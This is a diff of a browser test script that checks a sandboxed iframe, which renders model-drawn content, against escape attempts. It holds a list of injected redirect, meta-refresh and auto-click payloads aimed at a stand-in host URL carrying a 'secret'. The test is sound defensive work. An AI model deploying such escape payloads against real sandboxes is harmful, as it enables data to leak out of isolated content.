@@ -20,7 +20,11 @@ const attack = `<script>
 const browser = await chromium.launch(process.env.CHROMIUM_PATH
   ? { executablePath: process.env.CHROMIUM_PATH, args: ["--no-sandbox", "--disable-gpu"] } : {});
 const page = await browser.newPage();
-await page.setContent(`<iframe id=f sandbox="allow-scripts"></iframe>
+const HOME = "http://localhost:9/";   // a page without an address crashes Chrome when it frames the sandbox
+let shown = "";
+await page.route(HOME, (r) => r.fulfill({ contentType: "text/html", body: `<!doctype html>${shown}` }));
+const show = (html) => { shown = html; return page.goto(HOME); };
+await show(`<iframe id=f sandbox="allow-scripts"></iframe>
 <script>window.got = new Promise(res => addEventListener("message", e => {
   if (e.source === document.getElementById("f").contentWindow && e.data.__widget) res(e.data.payload); }));</script>`);
 await page.$eval("#f", (el, doc) => { el.srcdoc = doc; }, buildSrcDoc(attack));
@@ -35,17 +39,17 @@ const policy = /http-equiv="Content-Security-Policy" content="([^"]+)"/.exec(rea
 const away = "https://x.example/?secret";
 const leaving = [`<script>location.href = "${away}"</script>`, `<script>location.replace("${away}")</script>`, `<meta http-equiv="refresh" content="0;url=${away}">`, `<a id=a href="${away}">x</a><script>a.click()</script>`];
 const asked = [];
-await page.route("**/*", (r) => { asked.push(r.request().url()); return r.fulfill({ body: "out" }); });
+await page.route((url) => url.href !== HOME, (r) => { asked.push(r.request().url()); return r.fulfill({ body: "out" }); });
 async function leaves(html, head) {
   asked.length = 0;
-  await page.setContent(`${head}<iframe id=f sandbox="allow-scripts"></iframe>`);
+  await show(`${head}<iframe id=f sandbox="allow-scripts"></iframe>`);
   await page.$eval("#f", (el, doc) => { el.srcdoc = doc; }, buildSrcDoc(html));
   await page.waitForTimeout(700);
   return asked.length > 0;
 }
 if (!await leaves(leaving[0], "")) { console.error("This test no longer sees a frame leave."); process.exit(1); }
 for (const html of leaving) if (await leaves(html, `<meta http-equiv="Content-Security-Policy" content="${policy}">`)) { console.error("LEFT THE SANDBOX:", html); process.exit(1); }
-await page.unroute("**/*");
+await page.unrouteAll();
 console.log(`page policy held: ${leaving.length} ways of leaving were blocked`);
 
 // What a model writes into a drawing, once cleaned, holds nothing but drawing.
